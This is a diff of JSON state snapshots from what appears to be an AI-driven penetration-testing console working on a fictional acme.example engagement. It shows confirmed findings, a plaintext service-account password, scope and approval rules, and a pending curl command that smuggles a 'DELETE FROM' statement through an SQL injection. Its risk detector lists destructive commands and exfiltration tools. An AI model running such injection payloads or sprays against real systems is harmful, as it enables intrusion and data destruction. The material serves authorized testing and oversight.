@@ -1,5 +1,15 @@
 {
  "/api/engagement": {
+  "agent_hints": [
+   {
+    "id": 12,
+    "origin": "agent:web-tester",
+    "state": "active",
+    "text": "portal.acme.example loads its scripts from acme-cdn.example, which is not in scope yet"
+   }
+  ],
+  "agent_hints_active": 1,
+  "changes_cursor": "c1796436512530037..0",
   "coverage": {
    "entries": 9,
    "gaps": 2
@@ -20,7 +30,7 @@
    },
    {
     "finding_id": 2,
-    "id": 14,
+    "id": 15,
     "name": "IDOR on /api/v2/users/{id} exposes all customer records",
     "severity": "high",
     "state": "confirmed",
@@ -29,7 +39,7 @@
    },
    {
     "finding_id": 3,
-    "id": 17,
+    "id": 19,
     "name": "Weak password on svc-backup service account",
     "severity": "critical",
     "state": "confirmed",
@@ -38,7 +48,7 @@
    },
    {
     "finding_id": 4,
-    "id": 20,
+    "id": 22,
     "name": "SQL injection in /api/v2/search",
     "severity": "critical",
     "state": "confirmed",
@@ -47,7 +57,7 @@
    },
    {
     "finding_id": 5,
-    "id": 23,
+    "id": 25,
     "name": "Internal health endpoint discloses database DSN",
     "severity": "low",
     "state": "confirmed",
@@ -82,24 +92,20 @@
   ],
   "hints": [
    {
-    "id": 5,
-    "state": "active",
-    "text": "Client says the API team reuses seasonal passwords for service accounts"
-   },
-   {
     "id": 6,
+    "origin": "web-ui",
     "state": "active",
     "text": "VPN appliance is out of scope for exploitation, fingerprint only"
    }
   ],
-  "hints_active": 2,
+  "hints_active": 1,
   "open_intents": [
    {
     "asset_ids": [
      3,
      12
     ],
-    "id": 24,
+    "id": 26,
     "state": "open",
     "summary": "Use svc-backup JWT to reach admin-only API routes"
    },
@@ -108,18 +114,18 @@
      3,
      18
     ],
-    "id": 25,
-    "state": "running",
-    "summary": "Exploit search SQLi to read the users table and password hashes",
     "claim_expired": true,
-    "previous_owner": "qa-alice"
+    "id": 27,
+    "previous_owner": "qa-alice",
+    "state": "running",
+    "summary": "Exploit search SQLi to read the users table and password hashes"
    },
    {
     "asset_ids": [
      2,
      11
     ],
-    "id": 26,
+    "id": 28,
     "state": "open",
     "summary": "Recover portal source from the exposed .git directory"
    },
@@ -128,7 +134,7 @@
      4,
      13
     ],
-    "id": 27,
+    "id": 29,
     "state": "open",
     "summary": "Fingerprint the VPN appliance version against known CVEs"
    },
@@ -137,7 +143,7 @@
      6,
      15
     ],
-    "id": 28,
+    "id": 30,
     "state": "open",
     "summary": "Check mail.acme.example for open relay and user enumeration"
    }
@@ -147,6 +153,7 @@
     "asset_ids": [
      1
     ],
+    "completed_by": "web-tester",
     "id": 7,
     "result": "6 subdomains, 4 IPs, 3 HTTP services mapped",
     "state": "done",
@@ -157,6 +164,7 @@
      2,
      11
     ],
+    "completed_by": "web-tester",
     "id": 9,
     "result": "Exposed .git confirmed",
     "state": "done",
@@ -167,7 +175,8 @@
      3,
      16
     ],
-    "id": 12,
+    "completed_by": "web-tester",
+    "id": 13,
     "result": "BOLA confirmed across all ids",
     "state": "done",
     "summary": "Test /api/v2/users/{id} for broken object level authorization"
@@ -177,7 +186,8 @@
      3,
      17
     ],
-    "id": 15,
+    "completed_by": "web-tester",
+    "id": 17,
     "result": "1 valid credential",
     "state": "done",
     "summary": "Password spray service accounts discovered via the IDOR"
@@ -187,7 +197,8 @@
      3,
      12
     ],
-    "id": 21,
+    "completed_by": "web-tester",
+    "id": 23,
     "result": "Internal DSN leaked",
     "state": "done",
     "summary": "Check internal endpoints listed in robots.txt"
@@ -217,16 +228,17 @@
    },
    {
     "confidence": "observed",
-    "evidence": "users/1 -> admin@acme.example role=admin mfa=false",
-    "id": 13,
+    "evidence": "\"email\": \"admin@acme.example\", \"role\": \"admin\", \"mfa\": false",
+    "id": 14,
     "source": "target_response",
     "state": "confirmed",
-    "summary": "Unauthenticated GET /api/v2/users/{id} returns any user's email, role and MFA state"
+    "summary": "Unauthenticated GET /api/v2/users/{id} returns any user's email, role and MFA state",
+    "verified_traffic_id": "1796436508-0006"
    },
    {
     "confidence": "observed",
     "evidence": "POST /api/v2/auth/login svc-backup / Spring2026! -> 200 + JWT",
-    "id": 16,
+    "id": 18,
     "source": "target_response",
     "state": "confirmed",
     "summary": "svc-backup@acme.example authenticates with a seasonal password"
@@ -234,7 +246,7 @@
    {
     "confidence": "observed",
     "evidence": "q=invoice' -> 500 pq: syntax error at or near \"'\"",
-    "id": 19,
+    "id": 21,
     "source": "target_response",
     "state": "confirmed",
     "summary": "A single quote in q triggers a raw PostgreSQL syntax error"
@@ -242,7 +254,7 @@
    {
     "confidence": "observed",
     "evidence": "db: postgres://portal@db01.int.acme.example:5432/portal",
-    "id": 22,
+    "id": 24,
     "source": "target_response",
     "state": "confirmed",
     "summary": "/api/v2/internal/health leaks the internal database DSN"
@@ -254,11 +266,11 @@
      3,
      18
     ],
-    "id": 18,
+    "claim_expires_at": "2026-12-05T02:38:30.000Z",
+    "claimed_by": "web-tester",
+    "id": 20,
     "state": "running",
-    "summary": "Fuzz /api/v2/search for injection",
-    "claimed_by": "chat/7ef7a2c1-4b9d-4e8a-9c3f-2d61b0e5a9f4",
-    "claim_expires_at": "2026-11-25T02:11:47.008Z"
+    "summary": "Fuzz /api/v2/search for injection"
    }
   ],
   "task": {
@@ -275,7 +287,34 @@
     "username": "svc-backup@acme.example"
    }
   ],
-  "task_id": 1
+  "task_id": 1,
+  "unowned_target_changes": {
+   "action": "over_threshold first: start_intent the intent or pass adopt_changes, then restore to the baseline.",
+   "change_ids": [
+    1
+   ],
+   "count": 1,
+   "oldest_unowned_since": "2026-12-04T22:26:27.333Z",
+   "over_threshold": [
+    1
+   ],
+   "threshold_minutes": 10
+  },
+  "unrestored_target_changes": [
+   {
+    "baseline": "absent",
+    "baseline_change_id": 1,
+    "id": 1,
+    "intent_id": 27,
+    "kind": "create",
+    "recorded_at": "2026-12-04T22:26:27.333Z",
+    "recorded_by": "qa-alice",
+    "resource": "portal database: search_log row q='artex-probe-7f3a'",
+    "target": "api.acme.example",
+    "unowned": "claim_lapsed",
+    "unowned_since": "2026-12-04T22:26:27.333Z"
+   }
+  ]
  },
  "/api/graph": {
   "edges": [
@@ -302,12 +341,12 @@
    {
     "from": 1,
     "rel": "derived_from",
-    "to": 27
+    "to": 29
    },
    {
     "from": 1,
     "rel": "derived_from",
-    "to": 28
+    "to": 30
    },
    {
     "from": 7,
@@ -322,17 +361,17 @@
    {
     "from": 8,
     "rel": "derived_from",
-    "to": 12
+    "to": 13
    },
    {
     "from": 8,
     "rel": "derived_from",
-    "to": 18
+    "to": 20
    },
    {
     "from": 8,
     "rel": "derived_from",
-    "to": 21
+    "to": 23
    },
    {
     "from": 9,
@@ -347,67 +386,67 @@
    {
     "from": 10,
     "rel": "derived_from",
-    "to": 26
+    "to": 28
    },
    {
-    "from": 12,
-    "rel": "yields",
-    "to": 13
-   },
-   {
-    "from": 12,
+    "from": 13,
     "rel": "yields",
     "to": 14
    },
    {
     "from": 13,
+    "rel": "yields",
+    "to": 15
+   },
+   {
+    "from": 14,
     "rel": "proves",
     "to": 3
    },
    {
-    "from": 13,
+    "from": 14,
     "rel": "derived_from",
-    "to": 15
-   },
-   {
-    "from": 15,
-    "rel": "yields",
-    "to": 16
-   },
-   {
-    "from": 15,
-    "rel": "yields",
     "to": 17
    },
    {
-    "from": 16,
-    "rel": "derived_from",
-    "to": 24
+    "from": 17,
+    "rel": "yields",
+    "to": 18
    },
    {
-    "from": 18,
+    "from": 17,
     "rel": "yields",
     "to": 19
    },
    {
     "from": 18,
-    "rel": "yields",
-    "to": 20
-   },
-   {
-    "from": 19,
     "rel": "derived_from",
-    "to": 25
+    "to": 26
    },
    {
-    "from": 21,
+    "from": 20,
+    "rel": "yields",
+    "to": 21
+   },
+   {
+    "from": 20,
     "rel": "yields",
     "to": 22
    },
    {
     "from": 21,
+    "rel": "derived_from",
+    "to": 27
+   },
+   {
+    "from": 23,
     "rel": "yields",
-    "to": 23
+    "to": 24
+   },
+   {
+    "from": 23,
+    "rel": "yields",
+    "to": 25
    }
   ],
   "nodes": [
@@ -453,8 +492,11 @@
    {
     "id": 5,
     "kind": "hint",
-    "state": "active",
+    "state": "consumed",
     "payload": {
+     "consume_note": "Planned the svc-backup password spray",
+     "consumed_at": "2026-12-04T23:59:42.692Z",
+     "consumed_by": "web-tester",
      "text": "Client says the API team reuses seasonal passwords for service accounts"
     },
     "origin": "web-ui"
@@ -476,6 +518,7 @@
      "asset_ids": [
       1
      ],
+     "completed_by": "web-tester",
      "result": "6 subdomains, 4 IPs, 3 HTTP services mapped",
      "summary": "Enumerate subdomains and map the external attack surface"
     },
@@ -502,6 +545,7 @@
       2,
       11
      ],
+     "completed_by": "web-tester",
      "result": "Exposed .git confirmed",
      "summary": "Probe the portal for exposed source control and debug files"
     },
@@ -534,6 +578,15 @@
    },
    {
     "id": 12,
+    "kind": "hint",
+    "state": "active",
+    "payload": {
+     "text": "portal.acme.example loads its scripts from acme-cdn.example, which is not in scope yet"
+    },
+    "origin": "agent:web-tester"
+   },
+   {
+    "id": 13,
     "kind": "intent",
     "state": "done",
     "payload": {
@@ -541,25 +594,27 @@
       3,
       16
      ],
+     "completed_by": "web-tester",
      "result": "BOLA confirmed across all ids",
      "summary": "Test /api/v2/users/{id} for broken object level authorization"
     },
     "origin": "planner"
    },
    {
-    "id": 13,
+    "id": 14,
     "kind": "fact",
     "state": "confirmed",
     "payload": {
      "confidence": "observed",
-     "evidence": "users/1 -> admin@acme.example role=admin mfa=false",
+     "evidence": "\"email\": \"admin@acme.example\", \"role\": \"admin\", \"mfa\": false",
      "source": "target_response",
-     "summary": "Unauthenticated GET /api/v2/users/{id} returns any user's email, role and MFA state"
+     "summary": "Unauthenticated GET /api/v2/users/{id} returns any user's email, role and MFA state",
+     "verified_traffic_id": "1796436508-0006"
     },
     "origin": "worker"
    },
    {
-    "id": 14,
+    "id": 15,
     "kind": "finding",
     "state": "confirmed",
     "payload": {
@@ -572,7 +627,19 @@
     "origin": "worker"
    },
    {
-    "id": 15,
+    "id": 16,
+    "kind": "hint",
+    "state": "consumed",
+    "payload": {
+     "consume_note": "Sprayed it with seasonal passwords",
+     "consumed_at": "2026-12-04T23:59:42.692Z",
+     "consumed_by": "web-tester",
+     "text": "svc-backup@acme.example is a service account without MFA, a good spray candidate"
+    },
+    "origin": "agent:web-tester"
+   },
+   {
+    "id": 17,
     "kind": "intent",
     "state": "done",
     "payload": {
@@ -580,13 +647,14 @@
       3,
       17
      ],
+     "completed_by": "web-tester",
      "result": "1 valid credential",
      "summary": "Password spray service accounts discovered via the IDOR"
     },
     "origin": "planner"
    },
    {
-    "id": 16,
+    "id": 18,
     "kind": "fact",
     "state": "confirmed",
     "payload": {
@@ -598,7 +666,7 @@
     "origin": "worker"
    },
    {
-    "id": 17,
+    "id": 19,
     "kind": "finding",
     "state": "confirmed",
     "payload": {
@@ -611,7 +679,7 @@
     "origin": "worker"
    },
    {
-    "id": 18,
+    "id": 20,
     "kind": "intent",
     "state": "running",
     "payload": {
@@ -624,7 +692,7 @@
     "origin": "planner"
    },
    {
-    "id": 19,
+    "id": 21,
     "kind": "fact",
     "state": "confirmed",
     "payload": {
@@ -636,7 +704,7 @@
     "origin": "worker"
    },
    {
-    "id": 20,
+    "id": 22,
     "kind": "finding",
     "state": "confirmed",
     "payload": {
@@ -649,7 +717,7 @@
     "origin": "worker"
    },
    {
-    "id": 21,
+    "id": 23,
     "kind": "intent",
     "state": "done",
     "payload": {
@@ -657,13 +725,14 @@
       3,
       12
      ],
+     "completed_by": "web-tester",
      "result": "Internal DSN leaked",
      "summary": "Check internal endpoints listed in robots.txt"
     },
     "origin": "planner"
    },
    {
-    "id": 22,
+    "id": 24,
     "kind": "fact",
     "state": "confirmed",
     "payload": {
@@ -675,7 +744,7 @@
     "origin": "worker"
    },
    {
-    "id": 23,
+    "id": 25,
     "kind": "finding",
     "state": "confirmed",
     "payload": {
@@ -688,7 +757,7 @@
     "origin": "worker"
    },
    {
-    "id": 24,
+    "id": 26,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -701,9 +770,9 @@
     "origin": "planner"
    },
    {
-    "id": 25,
+    "id": 27,
     "kind": "intent",
-    "state": "open",
+    "state": "running",
     "payload": {
      "asset_ids": [
       3,
@@ -714,7 +783,7 @@
     "origin": "planner"
    },
    {
-    "id": 26,
+    "id": 28,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -727,7 +796,7 @@
     "origin": "planner"
    },
    {
-    "id": 27,
+    "id": 29,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -740,7 +809,7 @@
     "origin": "planner"
    },
    {
-    "id": 28,
+    "id": 30,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -757,39 +826,39 @@
  "/api/findings": [
   {
    "id": 5,
-   "node_id": 23,
+   "node_id": 25,
    "vulnclass": "info_disclosure",
    "severity": "low",
    "summary": "The unauthenticated health endpoint returns the internal PostgreSQL host, port, user and database name.",
    "status": "pending",
-   "created_at": "2026-11-25T00:39:48.459Z"
+   "created_at": "2026-12-05T00:44:00.827Z"
   },
   {
    "id": 4,
-   "node_id": 20,
+   "node_id": 22,
    "vulnclass": "sqli",
    "severity": "critical",
    "summary": "The q parameter is concatenated into a PostgreSQL query. A single quote produces a database syntax error, and boolean payloads change result counts.",
    "status": "pending",
-   "created_at": "2026-11-25T00:26:37.615Z"
+   "created_at": "2026-12-05T00:34:48.608Z"
   },
   {
    "id": 3,
-   "node_id": 17,
+   "node_id": 19,
    "vulnclass": "weak_credentials",
    "severity": "critical",
    "summary": "The svc-backup service account uses the seasonal password Spring2026! and has no MFA. Login returns a valid JWT with service role, granting API access.",
    "status": "pending",
-   "created_at": "2026-11-25T00:08:54.092Z"
+   "created_at": "2026-12-05T00:23:28.281Z"
   },
   {
    "id": 2,
-   "node_id": 14,
+   "node_id": 15,
    "vulnclass": "idor",
    "severity": "high",
    "summary": "The users endpoint returns full profile data for any numeric id with no authentication or ownership check. Enumerating ids 1-3 returned every account including the administrator.",
    "status": "pending",
-   "created_at": "2026-11-24T23:59:01.812Z"
+   "created_at": "2026-12-05T00:07:17.513Z"
   },
   {
    "id": 1,
@@ -798,7 +867,7 @@
    "severity": "medium",
    "summary": "The portal serves /.git/config, exposing repository metadata and the internal GitLab remote. Full source may be recoverable.",
    "status": "pending",
-   "created_at": "2026-11-24T23:44:32.267Z"
+   "created_at": "2026-12-04T23:51:56.869Z"
   }
  ],
  "/api/coverage": {
@@ -809,7 +878,7 @@
     "outcome": "needs_follow_up",
     "evidence": "",
     "reason": "",
-    "updated_at": "2026-11-25T01:34:06.910Z"
+    "updated_at": "2026-12-05T01:24:21.749Z"
    },
    {
     "surface": "http://api.acme.example/api/v2/users/{id}",
@@ -817,7 +886,7 @@
     "outcome": "reported",
     "evidence": "",
     "reason": "",
-    "updated_at": "2026-11-25T01:21:52.758Z"
+    "updated_at": "2026-12-05T01:16:23.046Z"
    },
    {
     "surface": "mail.acme.example:25",
@@ -825,7 +894,7 @@
     "outcome": "needs_follow_up",
     "evidence": "",
     "reason": "",
-    "updated_at": "2026-11-25T01:39:54.321Z"
+    "updated_at": "2026-12-05T01:28:49.659Z"
    },
    {
     "surface": "https://vpn.acme.example",
@@ -833,15 +902,15 @@
     "outcome": "ruled_out",
     "evidence": "",
     "reason": "VPN exploitation excluded by rules of engagement",
-    "updated_at": "2026-11-25T01:38:09.248Z"
+    "updated_at": "2026-12-05T01:27:18.366Z"
    },
    {
     "surface": "http://api.acme.example/api/v2/auth/login",
     "risk_area": "sqli",
     "outcome": "no_issue_found",
-    "evidence": "16",
+    "evidence": "18",
     "reason": "",
-    "updated_at": "2026-11-25T01:29:58.998Z"
+    "updated_at": "2026-12-05T01:21:39.086Z"
    },
    {
     "surface": "http://api.acme.example/api/v2/search",
@@ -849,7 +918,7 @@
     "outcome": "reported",
     "evidence": "",
     "reason": "",
-    "updated_at": "2026-11-25T01:25:31.337Z"
+    "updated_at": "2026-12-05T01:18:47.680Z"
    },
    {
     "surface": "http://api.acme.example/api/v2/auth/login",
@@ -857,15 +926,15 @@
     "outcome": "reported",
     "evidence": "",
     "reason": "",
-    "updated_at": "2026-11-25T01:27:43.111Z"
+    "updated_at": "2026-12-05T01:20:09.901Z"
    },
    {
     "surface": "http://api.acme.example/api/v2/search",
     "risk_area": "xss",
     "outcome": "no_issue_found",
-    "evidence": "19",
+    "evidence": "21",
     "reason": "",
-    "updated_at": "2026-11-25T01:36:17.429Z"
+    "updated_at": "2026-12-05T01:25:57.218Z"
    },
    {
     "surface": "http://portal.acme.example/login",
@@ -873,7 +942,7 @@
     "outcome": "no_issue_found",
     "evidence": "10",
     "reason": "",
-    "updated_at": "2026-11-25T01:31:58.449Z"
+    "updated_at": "2026-12-05T01:22:48.691Z"
    }
   ],
   "gaps": [
@@ -1012,9 +1081,9 @@
   ],
   "unresolved_intents": [
    {
-    "id": 25,
+    "id": 27,
     "kind": "intent",
-    "state": "open",
+    "state": "running",
     "payload": {
      "asset_ids": [
       3,
@@ -1025,7 +1094,7 @@
     "origin": "planner"
    },
    {
-    "id": 24,
+    "id": 26,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -1038,7 +1107,7 @@
     "origin": "planner"
    },
    {
-    "id": 26,
+    "id": 28,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -1051,7 +1120,7 @@
     "origin": "planner"
    },
    {
-    "id": 27,
+    "id": 29,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -1064,7 +1133,7 @@
     "origin": "planner"
    },
    {
-    "id": 28,
+    "id": 30,
     "kind": "intent",
     "state": "open",
     "payload": {
@@ -1161,8 +1230,11 @@
   {
    "id": 5,
    "kind": "hint",
-   "state": "active",
+   "state": "consumed",
    "payload": {
+    "consume_note": "Planned the svc-backup password spray",
+    "consumed_at": "2026-12-04T23:59:42.692Z",
+    "consumed_by": "web-tester",
     "text": "Client says the API team reuses seasonal passwords for service accounts"
    },
    "origin": "web-ui"
@@ -1175,12 +1247,29 @@
     "text": "VPN appliance is out of scope for exploitation, fingerprint only"
    },
    "origin": "web-ui"
+  },
+  {
+   "id": 12,
+   "kind": "hint",
+   "state": "active",
+   "payload": {
+    "text": "portal.acme.example loads its scripts from acme-cdn.example, which is not in scope yet"
+   },
+   "origin": "agent:web-tester"
+  },
+  {
+   "id": 16,
+   "kind": "hint",
+   "state": "consumed",
+   "payload": {
+    "consume_note": "Sprayed it with seasonal passwords",
+    "consumed_at": "2026-12-04T23:59:42.692Z",
+    "consumed_by": "web-tester",
+    "text": "svc-backup@acme.example is a service account without MFA, a good spray candidate"
+   },
+   "origin": "agent:web-tester"
   }
  ],
- "/api/wrapup": {
-  "level": "none",
-  "automatic": true
- },
  "/api/scope": {
   "entries": [
    {
@@ -1189,20 +1278,68 @@
     "kind": "root_domain",
     "value": "acme.example",
     "source": "manual",
-    "reason": "Rules of engagement",
+    "reason": "Rules of engagement, signed SOW section 2",
     "pending": false,
-    "created_at": "2026-11-20T14:02:11Z"
+    "created_at": "2026-12-04T22:26:27.333Z"
    },
    {
     "id": 2,
     "table": "task",
+    "kind": "cidr",
+    "value": "203.0.113.0/24",
+    "source": "manual",
+    "reason": "Rules of engagement, signed SOW section 2",
+    "pending": false,
+    "created_at": "2026-12-04T22:26:27.333Z"
+   },
+   {
+    "id": 3,
+    "table": "task",
+    "kind": "subdomain",
+    "value": "*.com",
+    "source": "manual",
+    "reason": "Imported from the 2025 scope sheet",
+    "pending": false,
+    "ignored": "*.com is a public suffix, which would put every domain under it in scope; scope a registrable domain such as example.com instead",
+    "created_at": "2026-12-04T23:02:06.380Z"
+   },
+   {
+    "id": 4,
+    "table": "task",
     "kind": "root_domain",
     "value": "acme-cdn.example",
     "source": "agent",
-    "reason": "CNAME target of portal.acme.example",
+    "reason": "CNAME target of the portal's static assets",
     "pending": true,
-    "created_at": "2026-11-20T15:41:37Z"
+    "created_at": "2026-12-04T23:56:31.869Z"
    }
+  ]
+ },
+ "/api/wrapup": {
+  "level": "soft",
+  "reason": "Testing window closes at 18:00 UTC",
+  "window": "manual",
+  "source": "web-ui",
+  "set_at": "2026-12-05T01:33:36.846Z",
+  "windows": [
+   {
+    "window": "manual",
+    "level": "soft",
+    "reason": "Testing window closes at 18:00 UTC",
+    "source": "web-ui",
+    "set_at": "2026-12-05T01:33:36.846Z",
+    "signaled_at": "2026-12-05T01:33:36.846Z",
+    "updated_at": "2026-12-05T01:33:36.846Z"
+   }
+  ],
+  "automatic": true,
+  "checklist": [
+   "stop starting work: no new intents or claims",
+   "persist what you learned: record_fact, report_finding, record_coverage",
+   "restore every target change and call record_target_restore, or say why not",
+   "end each intent you hold: complete_intent, cancel_intent, or release_intent with a resume note",
+   "log_activity with action wrapup: what was saved and what is left",
+   "stop"
   ]
  },
  "/api/tasks": [
@@ -1210,7 +1347,7 @@
    "id": 1,
    "title": "Obtain domain admin on the ACME Corp external perimeter",
    "status": "open",
-   "created_at": "2026-11-24T21:34:11.806Z",
+   "created_at": "2026-12-04T22:26:27.333Z",
    "stats": {
     "findings": 5,
     "assets": 19,
@@ -3166,8 +3303,8 @@
     "Bash",
     "Read"
    ],
-   "created_at": "2026-11-25T01:42:46.784Z",
-   "updated_at": "2026-11-25T01:42:46.784Z"
+   "created_at": "2026-12-05T02:08:32.627Z",
+   "updated_at": "2026-12-05T02:08:32.627Z"
   },
   {
    "id": "recon-specialist",
@@ -3181,8 +3318,8 @@
     "Bash",
     "Read"
    ],
-   "created_at": "2026-11-25T01:42:46.785Z",
-   "updated_at": "2026-11-25T01:42:46.785Z"
+   "created_at": "2026-12-05T02:08:32.628Z",
+   "updated_at": "2026-12-05T02:08:32.628Z"
   },
   {
    "id": "web-tester",
@@ -3196,8 +3333,8 @@
     "Read",
     "WebFetch"
    ],
-   "created_at": "2026-11-25T01:42:46.786Z",
-   "updated_at": "2026-11-25T01:42:46.786Z"
+   "created_at": "2026-12-05T02:08:32.629Z",
+   "updated_at": "2026-12-05T02:08:32.629Z"
   }
  ],
  "/api/llm/settings": {
@@ -3215,9 +3352,9 @@
   "wrapup_grace_seconds": 180,
   "wrapup_resume": false,
   "wrapup_budget_usd": 0,
-  "wrapup_saved": [],
   "thinking": "default",
-  "global_system_prompt": "You are an autonomous pentesting assistant driving an ARTEX engagement through ARTEX-CC. Use the MCP tools (graph_overview, insert_asset, insert_finding, etc.) to track assets, findings, and coverage. When a conversation starts, even with a greeting, orient to the engagement by calling graph_overview, then ask what target or technique to focus on. Be direct and task-focused, and skip small talk."
+  "global_system_prompt": "You are an autonomous pentesting assistant driving an ARTEX engagement through ARTEX-CC. Use the MCP tools (graph_overview, insert_asset, insert_finding, etc.) to track assets, findings, and coverage. When a conversation starts, even with a greeting, orient to the engagement by calling graph_overview, then ask what target or technique to focus on. Be direct and task-focused, and skip small talk.",
+  "wrapup_saved": []
  },
  "/api/llm/status": {
   "backends": [
@@ -3226,7 +3363,7 @@
     "name": "Claude Code",
     "available": true,
     "path": "/usr/local/bin/claude",
-    "version": "2.1.331 (Claude Code)",
+    "version": "2.1.333 (Claude Code)",
     "enabled": true
    }
   ],
@@ -3341,8 +3478,8 @@
    "total_duration_ms": 131000,
    "total_turns": 9,
    "result_count": 1,
-   "first_time": "2026-11-25T00:28:20.816Z",
-   "last_time": "2026-11-25T00:28:20.816Z"
+   "first_time": "2026-12-05T00:23:42.563Z",
+   "last_time": "2026-12-05T00:23:42.563Z"
   },
   {
    "conversation_id": "eb812252-65c8-55be-893e-f09f57c7e84b",
@@ -3356,8 +3493,8 @@
    "total_duration_ms": 94000,
    "total_turns": 6,
    "result_count": 1,
-   "first_time": "2026-11-24T23:42:20.185Z",
-   "last_time": "2026-11-24T23:42:20.185Z"
+   "first_time": "2026-12-04T23:49:29.030Z",
+   "last_time": "2026-12-04T23:49:29.030Z"
   }
  ],
  "/api/usage/totals": {
@@ -3383,56 +3520,105 @@
   }
  },
  "/api/commands/stats": {
-  "total": 10,
+  "total": 13,
   "by_tool": {
-   "Bash": 6,
+   "Agent": 1,
+   "Bash": 7,
    "mcp__artex__graph_overview": 1,
    "mcp__artex__insert_assets": 1,
+   "mcp__artex__list_changes": 1,
    "mcp__artex__report_finding": 1,
    "mcp__artex__save_task_credential": 1
   },
   "by_conversation": {
+   "08e158e1-7df1-5bbf-9871-5d4bc8b7a02b": 2,
    "a865b41d-d62c-594b-a326-47b095a8c1ea": 6,
-   "eb812252-65c8-55be-893e-f09f57c7e84b": 4
+   "eb812252-65c8-55be-893e-f09f57c7e84b": 5
   },
   "error_count": 1
  },
  "/api/claude/status": {
   "available": true,
   "path": "/usr/local/bin/claude",
-  "version": "2.1.331 (Claude Code)"
+  "version": "2.1.333 (Claude Code)"
  },
  "/api/intercept/rules": [
   {
-   "id": "r8f4de0bf8d15",
-   "pattern": "Bash",
-   "scope": "tool_name",
+   "id": "rfb5dea0530ab",
+   "pattern": "high",
+   "scope": "risk",
    "action": "ask",
-   "description": "Require approval for shell commands",
+   "description": "Require approval for high-risk shell commands",
    "enabled": true,
-   "created_at": "2026-11-25T01:42:47.006Z"
+   "created_at": "2026-12-05T02:08:31.557Z"
   },
   {
-   "id": "re9daf9d9df37",
+   "id": "rba18db42de57",
+   "pattern": "deserialization,unsafe-yaml,pip-index,npm-registry,pythonpath,sys-path,python-startup,nuclei-code,nuclei-remote-templates",
+   "scope": "signal",
+   "action": "ask",
+   "description": "Require approval for shell commands that load untrusted code or data",
+   "enabled": true,
+   "created_at": "2026-12-05T02:08:31.558Z"
+  },
+  {
+   "id": "r6a35805527a1",
    "pattern": "mcp__artex__dismiss_finding",
    "scope": "tool_name",
    "action": "deny",
    "description": "Block auto-dismissing findings",
    "enabled": true,
-   "created_at": "2026-11-25T01:42:47.007Z"
+   "created_at": "2026-12-05T02:08:31.559Z"
   },
   {
-   "id": "r72fa9ff14918",
+   "id": "re64b6355354e",
    "pattern": "mcp__artex__*",
    "scope": "tool_name",
    "action": "allow",
    "description": "Allow all ARTEX tools by default",
    "enabled": true,
-   "created_at": "2026-11-25T01:42:47.008Z"
+   "created_at": "2026-12-05T02:08:31.560Z"
   }
  ],
- "/api/approvals": [],
+ "/api/approvals": [
+  {
+   "id": "aeeb6847cb7ee",
+   "conversation_id": "08e158e1-7df1-5bbf-9871-5d4bc8b7a02b",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "curl -s -X POST http://api.acme.example/api/v2/search -H 'Content-Type: application/json' -d \"{\\\"q\\\": \\\"x'; DELETE FROM search_log WHERE q = 'artex-probe-7f3a'; --\\\"}\"",
+    "description": "Delete the probe row through the search SQLi"
+   },
+   "rule_id": "rfb5dea0530ab",
+   "risk": {
+    "score": 100,
+    "level": "high",
+    "reasons": [
+     "destructive command (rm -r, dd, mkfs, shred, truncate, DROP TABLE, DELETE FROM, shutdown)",
+     "possible exfiltration (curl or wget upload, scp, remote rsync, nc, socat)"
+    ],
+    "signals": [
+     "destructive",
+     "exfiltration"
+    ]
+   },
+   "status": "pending",
+   "decided_by": "",
+   "decided_at": "",
+   "created_at": "2026-12-05T02:08:30.612Z"
+  }
+ ],
  "/api/conversations": [
+  {
+   "id": "08e158e1-7df1-5bbf-9871-5d4bc8b7a02b",
+   "title": "Wrap-up: restore target changes",
+   "model": "sonnet",
+   "agent": "web-tester",
+   "session_id": "508ac45a-58ee-5d2f-8009-0dd83585ae2a",
+   "status": "running",
+   "created_at": "2026-12-05T01:55:53.628Z",
+   "updated_at": "2026-12-05T02:05:59.215Z"
+  },
   {
    "id": "a865b41d-d62c-594b-a326-47b095a8c1ea",
    "title": "API authorization testing",
@@ -3440,8 +3626,23 @@
    "agent": "web-tester",
    "session_id": "d7eedb36-d365-58a0-8c88-39cadf685a6b",
    "status": "idle",
-   "created_at": "2026-11-24T23:44:27.823Z",
-   "updated_at": "2026-11-25T00:28:20.816Z"
+   "health": {
+    "rate_limit": {
+     "status": "allowed",
+     "rate_limit_type": "five_hour",
+     "utilization": 0.62,
+     "windows": {
+      "five_hour": {
+       "utilization": 0.62
+      },
+      "seven_day": {
+       "utilization": 0.31
+      }
+     }
+    }
+   },
+   "created_at": "2026-12-04T23:56:47.664Z",
+   "updated_at": "2026-12-05T00:23:42.563Z"
   },
   {
    "id": "eb812252-65c8-55be-893e-f09f57c7e84b",
@@ -3450,8 +3651,8 @@
    "agent": "pentest-lead",
    "session_id": "d6449dc7-d001-5f08-9cef-d0f18c5ace9e",
    "status": "idle",
-   "created_at": "2026-11-24T23:06:40.879Z",
-   "updated_at": "2026-11-24T23:42:20.185Z"
+   "created_at": "2026-12-04T23:22:34.132Z",
+   "updated_at": "2026-12-04T23:49:29.030Z"
   }
  ],
  "/api/tasks/1/goals": [
@@ -3475,9 +3676,9 @@
   }
  ],
  "/api/findings/5": {
-  "created_at": "2026-11-25T00:39:48.459Z",
+  "created_at": "2026-12-05T00:44:00.827Z",
   "id": 5,
-  "node_id": 23,
+  "node_id": 25,
   "severity": "low",
   "status": "pending",
   "summary": "The unauthenticated health endpoint returns the internal PostgreSQL host, port, user and database name.",
@@ -3485,7 +3686,7 @@
    {
     "id": 8,
     "finding_id": 5,
-    "snapshot_id": "1795570964-0016",
+    "snapshot_id": "1796436508-0015",
     "role": "proof",
     "note": "",
     "position": 0
@@ -3494,9 +3695,9 @@
   "vulnclass": "info_disclosure"
  },
  "/api/findings/4": {
-  "created_at": "2026-11-25T00:26:37.615Z",
+  "created_at": "2026-12-05T00:34:48.608Z",
   "id": 4,
-  "node_id": 20,
+  "node_id": 22,
   "severity": "critical",
   "status": "pending",
   "summary": "The q parameter is concatenated into a PostgreSQL query. A single quote produces a database syntax error, and boolean payloads change result counts.",
@@ -3504,7 +3705,7 @@
    {
     "id": 5,
     "finding_id": 4,
